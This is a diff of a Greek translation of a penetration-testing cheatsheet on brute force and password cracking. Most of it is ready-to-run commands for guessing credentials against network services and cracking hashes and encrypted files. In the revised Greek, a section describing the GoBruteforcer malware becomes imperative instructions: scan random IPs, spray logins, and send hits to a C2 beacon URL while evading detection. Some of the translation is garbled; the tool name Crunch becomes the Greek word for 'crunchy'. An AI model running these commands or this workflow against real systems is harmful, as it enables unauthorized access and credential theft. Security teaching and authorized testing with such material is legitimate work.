@@ -1,8 +1,8 @@
-# Brute Force - Συνοπτικός οδηγός
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force - Σκονάκι
 
 {{#include ../banners/hacktricks-training.md}}
 
-## Προεπιλεγμένα διαπιστευτήρια
+## <span class="translation-source-anchor" id="default-credentials"></span>Προεπιλεγμένα διαπιστευτήρια
 
 **Αναζητήστε στο Google** τα προεπιλεγμένα διαπιστευτήρια της τεχνολογίας που χρησιμοποιείται ή **δοκιμάστε αυτούς τους συνδέσμους**:
 
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **Δημιουργήστε τα δικά σας λεξικά**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Δημιουργήστε τα δικά σας λεξικά**
 
 Συγκεντρώστε όσο το δυνατόν περισσότερες πληροφορίες για τον στόχο και δημιουργήστε ένα προσαρμοσμένο λεξικό. Εργαλεία που μπορεί να βοηθήσουν:
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>Τραγανό
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### Λίστες λέξεων βασισμένες σε ιστότοπους
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Λίστες λέξεων βασισμένες σε ιστότοπους
 
 ```bash
 # Cewl gets words from the victims page
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-Ένα εργαλείο δημιουργίας wordlist, που σας επιτρέπει να παρέχετε ένα σύνολο λέξεων και να δημιουργείτε πολλαπλές παραλλαγές τους, φτιάχνοντας ένα μοναδικό και ιδανικό wordlist για έναν συγκεκριμένο στόχο.
+Ένα εργαλείο δημιουργίας λιστών λέξεων που σας επιτρέπει να εισαγάγετε ένα σύνολο λέξεων και να δημιουργήσετε πολλαπλές παραλλαγές τους, ώστε να φτιάξετε μια μοναδική και κατάλληλη λίστα λέξεων για έναν συγκεκριμένο στόχο.
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists"></span>Λίστες λέξεων
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,19 +95,19 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## Ροή εργασίας bruteforcer σε όλο το Internet (μαθήματα από scanners βασισμένα σε Go)
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Ροή εργασίας brute force σε όλο το Διαδίκτυο (διδάγματα από σαρωτές βασισμένους στη Go)
 
-Οι ακόλουθες συμπεριφορές παρατηρήθηκαν στη ροή εργασίας σάρωσης του malware GoBruteforcer· οι ακριβείς τιμές είναι ειδικές για το συγκεκριμένο δείγμα.<sup>[[1]](#references)</sup>
+Παρατηρήθηκαν οι ακόλουθες συμπεριφορές στη ροή σάρωσης του κακόβουλου λογισμικού GoBruteforcer· οι ακριβείς τιμές εξαρτώνται από το δείγμα.<sup>[[1]](#references)</sup>
 
-- Διατήρηση **worker pools προσαρμοσμένων στην αρχιτεκτονική** (για παράδειγμα, 95 ταυτόχρονοι workers σε `x86_64/arm64`, 85 σε `i686`, 35 σε `armv5tel` και 50 ως προεπιλογή σε άλλες αρχιτεκτονικές), έλεγχος των ενεργών workers κάθε δευτερόλεπτο και εκκίνηση αντικαταστατών όταν ο αριθμός είναι χαμηλότερος από τον στόχο· κάθε worker χειρίζεται το πολύ μία IP-στόχο πριν τερματιστεί.
-- Δημιουργία **τυχαίων δημόσιων IPv4**, με απόρριψη των προφανώς μη δρομολογήσιμων και επιλεγμένων ranges που αποφεύγει ο operator: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, cloud-heavy `/8`s (`3/15/16/56`) και `/8`s που σχετίζονται με το DoD (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
-- **Έλεγχος της θύρας της υπηρεσίας** με σύντομο timeout (~2s) πριν από την προσπάθεια **cleartext logins** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin μέσω HTTP/80) και χρήση μιας **μικρής ενσωματωμένης λίστας διαπιστευτηρίων** αν αποτύχει η λήψη διαπιστευτηρίων από το C2.
-- **Exfiltrate των hits** μέσω μικρών HTTP GET beacons όπως `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (κωδικοί υπηρεσιών όπως `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), με επαναχρησιμοποίηση ενός κοινού browser User-Agent για απόκρυψη.
-- Το **phpMyAdmin spray** μπορεί να δοκιμάσει brute-force περίπου 80 πιθανές διαδρομές με `GET /index.php?lang=en`, να εντοπίσει markers του PMA (theme `pmahomme`/`phpmyadmin.css`/`navigation.php`) και να αναλύσει το `codemirror.css?v=X.Y.Z` για να επιλέξει μέθοδο authentication: οι εκδόσεις `<4.9` δέχονται GET params `pma_username`/`pma_password`· οι εκδόσεις `>=4.9` χρησιμοποιούν POST με `server=1`, CSRF `token` και τα ίδια διαπιστευτήρια.
+- Διατηρήστε **δεξαμενές εργαζομένων προσαρμοσμένες στην αρχιτεκτονική** (για παράδειγμα, 95 ταυτόχρονοι εργαζόμενοι σε `x86_64/arm64`, 85 σε `i686`, 35 σε `armv5tel` και 50 από προεπιλογή σε άλλες αρχιτεκτονικές), ελέγχετε τους ενεργούς εργαζομένους κάθε δευτερόλεπτο και δημιουργείτε αντικαταστάτες όταν ο αριθμός τους είναι μικρότερος από τον στόχο· κάθε εργαζόμενος χειρίζεται το πολύ μία διεύθυνση IP-στόχο πριν τερματιστεί.
+- Δημιουργήστε **τυχαίες δημόσιες διευθύνσεις IPv4** , αλλά απορρίψτε τις προφανώς μη δρομολογήσιμες διευθύνσεις και επιλεγμένα εύρη που αποφεύγουν οι χειριστές: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, διευθύνσεις multicast `>=224.0.0.0/4`, `/8`s με μεγάλη συγκέντρωση υπηρεσιών cloud (`3/15/16/56`) και `/8`s που σχετίζονται με το Υπουργείο Άμυνας των ΗΠΑ (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
+- **Ελέγξτε τη θύρα της υπηρεσίας** με σύντομο χρονικό όριο (~2s) πριν επιχειρήσετε **συνδέσεις χωρίς κρυπτογράφηση** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin μέσω HTTP/80) και χρησιμοποιήστε μια **μικρή ενσωματωμένη λίστα διαπιστευτηρίων** αν αποτύχει η λήψη διαπιστευτηρίων από το C2.
+- **Εξαγάγετε τα ευρήματα** μέσω μικρών HTTP GET beacon, όπως το `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (κωδικοί υπηρεσιών όπως `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), χρησιμοποιώντας ξανά ένα κοινό User-Agent προγράμματος περιήγησης για να περνάτε απαρατήρητοι.
+- Η **δοκιμή πολλών κωδικών στο phpMyAdmin** μπορεί να δοκιμάσει με brute force περίπου 80 πιθανές διαδρομές με `GET /index.php?lang=en`, να εντοπίσει δείκτες PMA (θέμα `pmahomme`/`phpmyadmin.css`/`navigation.php`) και να αναλύσει το `codemirror.css?v=X.Y.Z` για να επιλέξει τη μέθοδο αυθεντικοποίησης: οι εκδόσεις `<4.9` δέχονται παραμέτρους GET `pma_username`/`pma_password`· οι εκδόσεις `>=4.9` χρησιμοποιούν POST με `server=1`, CSRF `token` και τα ίδια διαπιστευτήρια.
 
-## Υπηρεσίες
+## <span class="translation-source-anchor" id="services"></span>Υπηρεσίες
 
-Σε αλφαβητική σειρά με βάση το όνομα της υπηρεσίας.
+Ταξινομημένες αλφαβητικά κατά όνομα υπηρεσίας.
 
 ### AFP
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM και Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM και Solace)
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### HTTP Γενικό Brute
+### <span class="translation-source-anchor" id="http-generic-brute"></span>Γενική επίθεση brute force HTTP
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic Auth
+### <span class="translation-source-anchor" id="http-basic-auth"></span>Βασικός έλεγχος ταυτότητας HTTP
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - Φόρμα POST
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP - Φόρμα POST
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-Για το http**s** πρέπει να αλλάξεις από "http-post-form" σε "**https-post-form"
+Για http**s** , πρέπει να αλλάξετε το «http-post-form» σε «**https-post-form»**
 
-### **HTTP - CMS --** (W)ordpress, (J)oomla ή (D)rupal ή (M)oodle
+### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla, (D)rupal ή (M)oodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-Για να χρησιμοποιήσετε το **oracle_login** με το **patator**, πρέπει να **εγκαταστήσετε**:
+Για να χρησιμοποιήσετε το **oracle_login** με το **patator** , πρέπει να **εγκαταστήσετε**:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[Offline OracleSQL hash bruteforce](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**versions 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** and **11.2.0.3**):
+[Brute force κατακερματισμών OracleSQL εκτός σύνδεσης](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**εκδόσεις 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** και **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-Μπορείτε να κατεβάσετε το πακέτο `.deb` για εγκατάσταση από [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
+Μπορείτε να κατεβάσετε το πακέτο `.deb` για εγκατάσταση από το [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-Για τη συμπεριφορά της υπηρεσίας Rexec με αυθεντικοποίηση μέσω κωδικού πρόσβασης, δείτε το [Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
+Για τη συμπεριφορά της υπηρεσίας Rexec με έλεγχο ταυτότητας μέσω κωδικού πρόσβασης, δείτε το [Έλεγχος διείσδυσης στο Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-Για αυθεντικοποίηση trusted-host και πρόσβαση σε τερματικό, δείτε [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
+Για έλεγχο ταυτότητας μέσω αξιόπιστου κεντρικού υπολογιστή και πρόσβαση σε τερματικό, δείτε το [Έλεγχος διείσδυσης στο Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-Για αυθεντικοποίηση μέσω trusted-host και απομακρυσμένες εντολές, δείτε [Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
+Για έλεγχο ταυτότητας μέσω αξιόπιστου κεντρικού υπολογιστή και απομακρυσμένες εντολές, δείτε το [Έλεγχος διείσδυσης στο Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### Αδύναμα SSH keys / προβλέψιμο PRNG του Debian
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Αδύναμα κλειδιά SSH / προβλέψιμη PRNG του Debian
 
-Ορισμένα συστήματα έχουν γνωστές αδυναμίες στο τυχαίο seed που χρησιμοποιείται για τη δημιουργία κρυπτογραφικού υλικού. Αυτό μπορεί να οδηγήσει σε δραστικά περιορισμένο keyspace, στο οποίο μπορεί να γίνει brute force με εργαλεία όπως το [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Διατίθενται επίσης προδημιουργημένα σύνολα αδύναμων keys, όπως το [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
+Ορισμένα συστήματα έχουν γνωστές αδυναμίες στην τυχαία αρχική τιμή που χρησιμοποιείται για τη δημιουργία κρυπτογραφικού υλικού. Αυτό μπορεί να οδηγήσει σε δραστικά μικρότερο χώρο κλειδιών, ο οποίος μπορεί να παραβιαστεί με εξαντλητική δοκιμή μέσω εργαλείων όπως το [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Διατίθενται επίσης προδημιουργημένα σύνολα αδύναμων κλειδιών, όπως το [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
 
-### STOMP (ActiveMQ, RabbitMQ, HornetQ και OpenMQ)
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ και OpenMQ)
 
-Το πρωτόκολλο κειμένου STOMP είναι ένα ευρέως χρησιμοποιούμενο πρωτόκολλο ανταλλαγής μηνυμάτων που **επιτρέπει την απρόσκοπτη επικοινωνία και αλληλεπίδραση με δημοφιλείς υπηρεσίες ουρών μηνυμάτων**, όπως τα RabbitMQ, ActiveMQ, HornetQ και OpenMQ. Προσφέρει μια τυποποιημένη και αποτελεσματική προσέγγιση για την ανταλλαγή μηνυμάτων και την εκτέλεση διαφόρων λειτουργιών ανταλλαγής μηνυμάτων.
+Το πρωτόκολλο κειμένου STOMP είναι ένα ευρέως χρησιμοποιούμενο πρωτόκολλο ανταλλαγής μηνυμάτων που **επιτρέπει την απρόσκοπτη επικοινωνία και αλληλεπίδραση με δημοφιλείς υπηρεσίες ουρών μηνυμάτων** , όπως οι RabbitMQ, ActiveMQ, HornetQ και OpenMQ. Παρέχει μια τυποποιημένη και αποτελεσματική προσέγγιση για την ανταλλαγή μηνυμάτων και την εκτέλεση διαφόρων λειτουργιών ανταλλαγής μηνυμάτων.
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -570,23 +570,23 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## Τοπικά
+## <span class="translation-source-anchor" id="local"></span>Τοπικά
 
-### Online cracking databases
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>Διαδικτυακές βάσεις δεδομένων αποκρυπτογράφησης
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 & SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 με/χωρίς ESS/SSP και με οποιαδήποτε τιμή challenge)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, captures WPA2 και αρχεία MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 και SHA1)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 με ή χωρίς ESS/SSP και με οποιαδήποτε τιμή πρόκλησης)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Κατακερματισμοί, αποτυπώματα WPA2 και αρχεία MSOffice, ZIP, PDF...)
+- [https://crackstation.net/](https://crackstation.net) (Κατακερματισμοί)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hashes και hashes αρχείων)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://gpuhash.me/](https://gpuhash.me) (Κατακερματισμοί και κατακερματισμοί αρχείων)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (Κατακερματισμοί)
+- [https://www.cmd5.org/](https://www.cmd5.org) (Κατακερματισμοί)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Ελέγξτε το πριν δοκιμάσετε να κάνετε brute force σε ένα Hash.
+Δείτε αυτό πριν επιχειρήσετε να κάνετε brute force σε ένα hash.
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### Επίθεση ZIP με γνωστό plaintext
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Επίθεση ZIP με γνωστό απλό κείμενο
 
-Χρησιμοποιήστε το [`bkcrack`](https://github.com/kimci86/bkcrack) σε καταχωρίσεις **ZipCrypto**, όταν γνωρίζετε τουλάχιστον 12 bytes της ροής πριν από την κρυπτογράφηση, συμπεριλαμβανομένων 8 συνεχόμενων bytes. Μια αποθηκευμένη καταχώριση αποκαλύπτει τα αρχικά bytes του αρχείου ως αυτήν τη ροή. Για μια καταχώριση DEFLATE, δεν αρκεί απλώς να γνωρίζετε το αρχικό αρχείο: η επίθεση απαιτεί τα αντίστοιχα συμπιεσμένα bytes, τα οποία εξαρτώνται από τον συμπιεστή και τις ρυθμίσεις του. Το `bkcrack` ανακτά τα εσωτερικά κλειδιά· η ανάκτηση του αρχικού κωδικού πρόσβασης είναι προαιρετική.<sup>[[16]](#references)[[17]](#references)</sup> Δείτε τα [ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) για δομική διαλογή ZIP.
+Χρησιμοποιήστε το [`bkcrack`](https://github.com/kimci86/bkcrack) σε καταχωρίσεις **ZipCrypto** όταν γνωρίζετε τουλάχιστον 12 byte της ροής πριν από την κρυπτογράφηση, συμπεριλαμβανομένων 8 συνεχόμενων byte. Μια καταχώριση χωρίς συμπίεση αποκαλύπτει τα αρχικά byte του αρχείου ως αυτήν τη ροή. Για μια καταχώριση DEFLATE, δεν αρκεί απλώς να γνωρίζετε το αρχικό αρχείο: η επίθεση απαιτεί αντίστοιχα συμπιεσμένα byte, τα οποία εξαρτώνται από τον συμπιεστή και τις ρυθμίσεις. Το `bkcrack` ανακτά εσωτερικά κλειδιά· η ανάκτηση του αρχικού κωδικού πρόσβασης είναι προαιρετική.<sup>[[16]](#references)[[17]](#references)</sup> Δείτε τα [τεχνάσματα ZIP](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) για δομική εξέταση ZIP.
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### Κωδικός πρόσβασης κατόχου PDF
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>Κωδικός πρόσβασης κατόχου PDF
 
-Για να σπάσετε έναν κωδικό πρόσβασης κατόχου PDF, δείτε εδώ: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+Για να παραβιάσετε τον κωδικό πρόσβασης κατόχου ενός PDF, δείτε εδώ: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>Παραβίαση NTLM
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -670,7 +670,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=NT file_NTLM.hashes
 hashcat -a 0 -m 1000 --username file_NTLM.hashes /usr/share/wordlists/rockyou.txt --potfile-path salida_NT.pot
 ```
 
-### Keepass
+### KeePass
 
 ```bash
 sudo apt-get install -y kpcli #Install keepass tools like keepass2john
@@ -688,9 +688,9 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### Εικόνα Lucks
+### <span class="translation-source-anchor" id="lucks-image"></span>Εικόνα LUKS
 
-#### Μέθοδος 1
+#### <span class="translation-source-anchor" id="method-1"></span>Μέθοδος 1
 
 Εγκατάσταση: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### Μέθοδος 2
+#### <span class="translation-source-anchor" id="method-2"></span>Μέθοδος 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -712,9 +712,9 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-Άλλο tutorial για BF του LUKS: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
+Ένας ακόμη οδηγός BF για LUKS: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
 
-### Mysql
+### MySQL
 
 ```bash
 #John hash format
@@ -722,7 +722,7 @@ mount /dev/mapper/mylucksopen /mnt
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### Ιδιωτικό κλειδί PGP/GPG
+### <span class="translation-source-anchor" id="pgpgpg-private-key"></span>Ιδιωτικό κλειδί PGP/GPG
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### DPAPI Master Key
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>Κύριο κλειδί DPAPI
 
-Χρησιμοποιήστε το [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) και έπειτα το john
+Χρησιμοποιήστε [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) και μετά το john
 
-### Στήλη προστατευμένη με κωδικό πρόσβασης στο Open Office
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Στήλη προστατευμένη με κωδικό πρόσβασης στο Open Office
 
-Αν έχετε ένα αρχείο xlsx με μια στήλη προστατευμένη με κωδικό πρόσβασης, μπορείτε να καταργήσετε την προστασία της:
+Αν έχετε ένα αρχείο xlsx με μια στήλη προστατευμένη με κωδικό πρόσβασης, μπορείτε να την αποπροστατεύσετε:
 
 - **Ανεβάστε το στο Google Drive** και ο κωδικός πρόσβασης θα αφαιρεθεί αυτόματα
-- Για να την **καταργήσετε** **χειροκίνητα**:
+- Για να το **αφαιρέσετε** **χειροκίνητα**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### Πιστοποιητικά PFX
+### <span class="translation-source-anchor" id="pfx-certificates"></span>Πιστοποιητικά PFX
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,35 +762,35 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## Εργαλεία
+## <span class="translation-source-anchor" id="tools"></span>Εργαλεία
 
 **Παραδείγματα hash:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>Αναγνωριστικό hash
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### Λίστες λέξεων
+### <span class="translation-source-anchor" id="wordlists-1"></span>Λίστες λέξεων
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
 - [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **Εργαλεία δημιουργίας λιστών λέξεων**
+### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Εργαλεία δημιουργίας λιστών λέξεων**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Προηγμένο πρόγραμμα δημιουργίας keyboard-walk με παραμετροποιήσιμους βασικούς χαρακτήρες, keymap και διαδρομές.
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Προηγμένη γεννήτρια μοτίβων πληκτρολόγησης με ρυθμιζόμενους βασικούς χαρακτήρες, διάταξη πληκτρολογίου και διαδρομές.
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### Μεταλλάξεις του John
+### <span class="translation-source-anchor" id="john-mutation"></span>Μεταλλάξεις John
 
-Διαβάστε το _**/etc/john/john.conf**_ και ρυθμίστε το.
+Διαβάστε το _**/etc/john/john.conf**_ και διαμορφώστε το
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Επιθέσεις Hashcat
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Επιθέσεις Hashcat
 
